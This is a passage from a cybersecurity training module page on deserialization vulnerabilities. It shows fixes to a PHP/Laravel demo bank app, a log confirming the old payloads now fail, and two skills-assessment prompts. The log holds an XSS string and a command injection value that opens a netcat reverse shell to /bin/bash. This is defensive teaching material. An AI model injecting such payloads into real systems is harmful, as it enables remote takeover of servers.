+        &lt;<span class="hljs-title">input</span> <span class="hljs-title">type</span>="<span class="hljs-title">file</span>" <span class="hljs-title">class</span>="<span class="hljs-title">form</span>-<span class="hljs-title">control</span>-<span class="hljs-title">file</span>" <span class="hljs-title">id</span>="<span class="hljs-title">ppic</span>" <span class="hljs-title">name</span>="<span class="hljs-title">profile_pic</span>"&gt;
+        @<span class="hljs-title">if</span> ($<span class="hljs-title">errors</span>-&gt;<span class="hljs-title">has</span>('<span class="hljs-title">profile_pic</span>'))
+        &lt;<span class="hljs-title">span</span> <span class="hljs-title">class</span>="<span class="hljs-title">text</span>-<span class="hljs-title">danger</span>"&gt;</span>{{ <span class="hljs-variable">$errors</span>-&gt;<span class="hljs-title function_ invoke__">first</span>(<span class="hljs-string">'profile_pic'</span>) }}&lt;/span&gt;
+        @<span class="hljs-keyword">endif</span>
+    &lt;/div&gt;
+...
+</code></pre></div><p>Attempting to upload the PHAR (or any other non-image) should result in an error message instead of letting it go through.</p>
+<p><img class="md-image" src="../../assets/media/1b/1bef2e05e097b364.webp" alt="HTBank settings page logged in as 'pentest'. Form for updating username, email, password, and profile picture. Error message: 'The profile pic must be an image.' Options for settings and logout. Contact details include hotline and support email." width="1600" height="408" loading="lazy" decoding="async" data-full="../../assets/media/1b/1bef2e05e097b364.webp" data-caption="HTBank settings page logged in as 'pentest'. Form for updating username, email, password, and profile picture. Error message: 'The profile pic must be an image.' Options for settings and logout. Contact details include hotline and support email."></p>
+<p>Next, to address PHP automatically deserializing PHAR metadata, we should upgrade the project to use the newest version of PHP or at least version 8.0, where this is disabled by default. I'm not going to go through all the steps here, though.</p>
+<p>Last but not least, to address the XSS issue in the settings page, we should update the template (<code>resources/views/settings.blade.php</code>) to use <code>{{ ... }}</code> instead of <code>{!! ... !!}</code>:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+&lt;p <span class="hljs-class"><span class="hljs-keyword">class</span>="<span class="hljs-title">text</span>-<span class="hljs-title">success</span>"&gt;</span>{{ <span class="hljs-title class_">Session</span>::<span class="hljs-title function_ invoke__">get</span>(<span class="hljs-string">'ie-message'</span>) }}&lt;/p&gt;
+...
+</code></pre></div><p>At this point, the vulnerabilities should all be fixed! If we run the new server, log in and click on <code>Export Settings</code> we will get a value similar to this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo eyJuYW1lIjoicGVudGVzdCIsImVtYWlsIjoicGVudGVzdEB0ZXN0LmNvbSIsInBhc3N3b3JkIjoiJDJ5JDEwJHU1bzZ1MkViak9tb2JRalZ0dTg3UU84WndRc0RkMnp6b3Fqd1MwLjV6dVByM2hxazl3ZmRhIiwicHJvZmlsZV9waWMiOiJ1cGxvYWRzXC83ZTRjMDkwZjdhMjBkMmI5YmVkYmE3ZGEwNTAyN2UzOS5qcGcifQ== | base64 -d
+{"name":"pentest","email":"pentest@test.com","password":"$2y$10$u5o6u2EbjOmobQjVtu87QO8ZwQsDd2zzoqjwS0.5zuPr3hqk9wfda","profile_pic":"uploads\/7e4c090f7a20d2b9bedba7da05027e39.jpg"}
+</code></pre></div><p>Our custom attack payloads will not work anymore, nor for the XSS...</p>
+<p><img class="md-image" src="../../assets/media/0f/0f8e7b100abf7257.webp" alt="Import/Export Settings panel showing imported settings for '<script>alert(1)</script>'. Buttons for 'Import Settings' and 'Export Settings'." width="1301" height="313" loading="lazy" decoding="async" data-full="../../assets/media/0f/0f8e7b100abf7257.webp" data-caption="Import/Export Settings panel showing imported settings for '<script>alert(1)</script>'. Buttons for 'Import Settings' and 'Export Settings'."></p>
+<p>... nor for the command injection ...</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">tail /tmp/htbank.log 
+[13.10.2022 12:35:15] Serialized user 'pentest'
+[13.10.2022 12:35:55] Serialized user '&lt;script&gt;alert(1)&lt;/script&gt;'
+[13.10.2022 12:36:02] Unserialized user '&lt;script&gt;alert(1)&lt;/script&gt;'
+[13.10.2022 12:37:56] Serialized user 'pentest'
+[13.10.2022 12:37:57] Unserialized user 'pentest'
+[13.10.2022 12:38:08] Serialized user 'example'
+[13.10.2022 12:38:10] Serialized user 'example'
+[13.10.2022 12:38:11] Unserialized user 'example'
+[13.10.2022 12:38:38] Serialized user '"; nc -nv 172.17.0.0.1 9999 -e /bin/bash; #'
+[13.10.2022 12:38:41] Unserialized user '"; nc -nv 172.17.0.0.1 9999 -e /bin/bash; #'
+</code></pre></div><p>... and trying the PHPGGC payload will result in a server error (when PHP tries to access <code>$userSettings-&gt;name</code> after decoding the "JSON" object).</p>
+<p><img class="md-image" src="../../assets/media/5d/5ded7c64ffefc038.webp" alt="500 | SERVER ERROR message on a dark background." width="1301" height="235" loading="lazy" decoding="async" data-full="../../assets/media/5d/5ded7c64ffefc038.webp" data-caption="500 | SERVER ERROR message on a dark background."></p>
+</div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Skills Assessment I<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>You are tasked with testing the <code>HTBrain</code> note-taking application for vulnerabilities.</p>
+<ul>
+<li><strong>Your Second Brain</strong>: "Your mind is for having ideas, not holding them.", so don't overload your brain with ideas; just dump them into HTBrain.</li>
+<li><strong>Convenient</strong>: Our web app allows you to write down your thoughts and quick notes easily and securely.</li>
+<li><strong>Secure</strong>: Our web app does not require any authentication or logins; all data is stored on the front end, and nothing is saved on our servers.</li>
+</ul>
+<p>This is a white-box assessment, so the application's source code is available for you to look through.</p>
+<p><img class="md-image" src="../../assets/media/96/96e198e5cf8aafbf.webp" alt="Note-taking interface with a title field and lined paper for writing thoughts and ideas. Character count 0/4000. 'Save' button below." width="1324" height="546" loading="lazy" decoding="async" data-full="../../assets/media/96/96e198e5cf8aafbf.webp" data-caption="Note-taking interface with a title field and lined paper for writing thoughts and ideas. Character count 0/4000. 'Save' button below."></p>
+</div></section>
+<section class="lesson" id="section-15" data-section="15"><div class="lesson-kicker">Bagian 15</div><h1>Skills Assessment II<a class="anchor" href="#section-15" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The company <code>HTBear GmbH</code> wants you to test their website for vulnerabilities. Certainly, the "internet's oldest security blog" wouldn't have any security vulnerabilities? That would just be ironic...</p>
+<p>Note that, unlike the previous assessment, this is a black-box test (no source code is given). Use what you've learned in this module and work with what you are given!</p>
+<p><img class="md-image" src="../../assets/media/f2/f274f37495aec790.webp" alt="Security blog page titled 'H4CK T3H B3@R'. Posts include 'What is a CVSS score?', 'CVE-2019-0232', and 'Account takeover via leaked session cookie - HackerOne #745324'. Options to log in and register. Placeholder text for post content." width="1600" height="748" loading="lazy" decoding="async" data-full="../../assets/media/f2/f274f37495aec790.webp" data-caption="Security blog page titled 'H4CK T3H B3@R'. Posts include 'What is a CVSS score?', 'CVE-2019-0232', and 'Account takeover via leaked session cookie - HackerOne #745324'. Options to log in and register. Placeholder text for post content."></p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">15 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to Serialization</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Introduction</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">PHP Serialization</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Python Serialization</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Introduction to Deserialization Attacks</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Introduction</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">History</a></li><li><a href="#section-2-h2-3" data-toc-link="section-2-h2-3">Attacks</a></li><li><a href="#section-2-h2-4" data-toc-link="section-2-h2-4">Identifying Serialization</a></li><li><a href="#section-2-h2-5" data-toc-link="section-2-h2-5">Onwards</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Identifying a Vulnerability (PHP)</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Scenario (HTBank)</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Exploring the Site</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Object Injection (PHP)</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Updating our Email Address</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Reflected XSS</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>RCE: Magic Methods</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Magic Methods</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Getting a Reverse Shell</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Other Attacks</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>RCE: Phar Deserialization</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Finding the Vulnerability</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Introduction to PHAR Deserialization</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Exploiting PHAR Deserialization</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Tools of the Trade (PHP Deserialization)</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">PHPGGC</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">PHAR(GGC)</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Identifying a Vulnerability (Python)</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Scenario (HTBooks)</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Initial Recon</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Object Injection (Python)</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Setting our Role</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Remote Code Execution</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Getting RCE</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Tools of the Trade (Python Deserialization)</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Current State</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">JSONPickle</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">YAML (PyYAML, ruamel.yaml)</a></li><li><a href="#section-11-h2-4" data-toc-link="section-11-h2-4">PEAS</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Patching Deserialization Vulnerabilities</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">Introduction to HMACs</a></li><li><a href="#section-12-h2-2" data-toc-link="section-12-h2-2">Patching HTBooks</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>Avoiding Deserialization Vulnerabilities</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">Introduction to Safe Data Formats</a></li><li><a href="#section-13-h2-2" data-toc-link="section-13-h2-2">Updating HTBank</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Skills Assessment I</span></a></li><li><a href="#section-15" data-toc-link="section-15"><span class="toc-num">15</span><span>Skills Assessment II</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../introduction-to-binary-fuzzing/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Introduction to Binary Fuzzing</strong></a>
+  <a class="module-nav-link next" href="../introduction-to-nosql-injection/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Introduction to NoSQL Injection</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
